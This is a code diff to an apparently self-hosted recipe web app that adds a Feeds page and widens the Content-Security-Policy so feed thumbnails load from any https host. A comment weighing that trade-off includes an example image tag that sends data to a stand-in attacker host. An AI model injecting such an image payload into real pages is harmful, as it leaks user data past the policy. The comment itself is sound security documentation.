@@ -37,7 +37,7 @@ from . import search
 from . import restore as restore_mod
 from .ml import service as learning
 from .file_validation import MAX_UPLOAD_BYTES
-from .routes import common, backup as backup_routes, email as email_routes, ingest as ingest_routes, recipes as recipes_routes, settings as settings_routes
+from .routes import common, backup as backup_routes, email as email_routes, feeds as feeds_routes, ingest as ingest_routes, recipes as recipes_routes, settings as settings_routes
 from .routes.backup import _scheduled_backup_loop
 from .routes.common import BACKUP_TMP_DIR, _HttpsOnly, _https_only_response, _inflight_lock, _restoring, _settings_lock_refusal, refresh_user_keywords
 from .routes.email import _daily_email_scan_loop
@@ -495,8 +495,9 @@ async def restore_guard(request: Request, call_next):
 
 
 # Changes the learned models train on: recipes saved, edited or deleted,
-# tags changed, batch and email imports.
-_RETRAIN_AFTER = re.compile(r"^/api/(recipes|tags|tag-groups|ingest/(url|pdf)/batch|email-settings/scan|import|recently-deleted)(/|$)")
+# tags changed, batch and email imports, a recipe added from the Feeds page.
+_RETRAIN_AFTER = re.compile(r"^/api/(recipes|tags|tag-groups|ingest/(url|pdf)/batch|email-settings/scan|import|recently-deleted"
+                            r"|feed-items/\d+/add)(/|$)")
 
 
 @app.middleware("http")
@@ -767,6 +768,16 @@ def _security_headers(request: Request, response):
       not (it has none). Images may also be data: and blob: (the HTML
       export, photo previews). The main page may also reach the What to
       eat? port: Settings checks whether it answers.
+      On the main port, img-src also allows any https: host, for the Feeds
+      page's thumbnails, which the browser loads straight from each blog
+      (0256). A trade-off, accepted: #feeds is a hash route in this same
+      document, so it can't have a policy of its own, and the widening is
+      app-wide. Any future markup-injection bug could load an image from
+      any https host, e.g. <img src="https://attacker.example/?d=...">, a
+      way to send data out that connect-src otherwise closes. script-src,
+      connect-src and the rest are unchanged, Referrer-Policy (below)
+      covers such an image too, and SECURITY.md says so. The What to eat?
+      port has no feeds and keeps the strict img-src.
     - frame-ancestors 'none' and X-Frame-Options: DENY: never shown inside
       another site's page, where a hidden frame could start an import
       (/?share_url=) or trick taps (Claude review round 9).
@@ -776,8 +787,9 @@ def _security_headers(request: Request, response):
     Not sent: Strict-Transport-Security. It covers every port of a host
     name, and the app deliberately keeps plain http:// working beside its
     HTTPS address (8090, and What to eat? on 8091, which has no HTTPS)."""
-    connect = "'self'"
+    connect, images = "'self'", "'self' data: blob:"
     if request.scope.get("app") is not picker_app:
+        images += " https:"             # feed thumbnails (above); not the picker's page
         try:
             parts = urlsplit(picker.picker_url(request))
             connect += f" {parts.scheme}://{parts.netloc}"
@@ -785,7 +797,7 @@ def _security_headers(request: Request, response):
             log.debug("CSP: no picker address for connect-src", exc_info=True)
     response.headers["Content-Security-Policy"] = (
         "default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline'; "
-        "img-src 'self' data: blob:; font-src 'self'; "
+        f"img-src {images}; font-src 'self'; "
         f"connect-src {connect}; manifest-src 'self'; worker-src 'self'; "
         "object-src 'none'; base-uri 'self'; form-action 'self'; frame-ancestors 'none'")
     response.headers["X-Frame-Options"] = "DENY"
@@ -917,7 +929,7 @@ def healthz():
 # file in 0140). Included before the picker's and the static mounts below,
 # in the order they were declared here.
 for _router in (ingest_routes.router, recipes_routes.router, email_routes.router, settings_routes.router,
-                backup_routes.router):
+                backup_routes.router, feeds_routes.router):
     app.include_router(_router)
 app.include_router(picker.router)
 app.include_router(picker.settings_router)
